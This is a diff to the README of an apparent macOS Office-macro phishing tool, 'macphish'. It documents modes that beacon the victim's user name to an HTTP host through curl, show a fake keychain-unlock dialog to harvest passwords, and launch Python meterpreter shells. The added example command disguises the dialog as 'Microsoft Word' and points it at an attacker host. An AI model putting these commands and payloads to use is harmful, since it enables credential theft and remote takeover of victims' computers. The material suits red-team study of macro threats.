@@ -1,5 +1,4 @@
 
-The attack modes beacon and creds will automatically generate a macro 
 # beacon (Office 2011/Office 2016)
 This mode generates a simple 'beacon' payload that will signal a HTTP server. This module is useful for stats/evidence when no access to user files is required. The HTTP request will include the user name that executed the payload. We are using curl here but it is very easy to change it to nslookup, ping, dig, etc.
 
@@ -18,6 +17,14 @@ To generate the Applescript payload to be executed from a shell:
 
     $./macphish.py -a creds -lh <host> 
 
+To customize the icon, title and message used in the dialog:
+
+    ./macphish.py -lh <host> -a creds -t <title> -msg <msg> -i <icon>
+
+For example, to use the keychain icon:
+
+    ./macphish.py -lh 0xdead -a creds -t "Microsoft Word" -msg "Unlock your keychain to decrypt this file" -i "file \"Applications:Utilities:Keychain Access.app:Contents:Resources:AppIcon.icns\""
+
 # meterpreter (Office 2011/Office 2016 with limitations)
 This module generates python meterpreter payloads. In Office 2016, it will run inside the App Sandbox. 
 
@@ -25,9 +32,9 @@ To generate a macro that will execute a Python meterpreter payload (Note that on
 
     $./macphish.py -a meterpreter -lh <host> -lp <port> -p <payload type> -m
 
-# meterpreter (Office 2016)
+# meterpreter-grant (Office 2011/Office 2016)
 
-This payload executes a Python meterpreter.
+This payload executes a Python meterpreter after calling GrantAccessToMultipleFiles(/Users/<user>/Documents). The meterpreter shell will have access to user documents if permissions are granted. Additionally, the document must be run from anywhere (including subfolders) inside the Documents folder.
 
 To generate a macro that will execute a Python meterpreter payload (Note that only Python payloads will work):
 
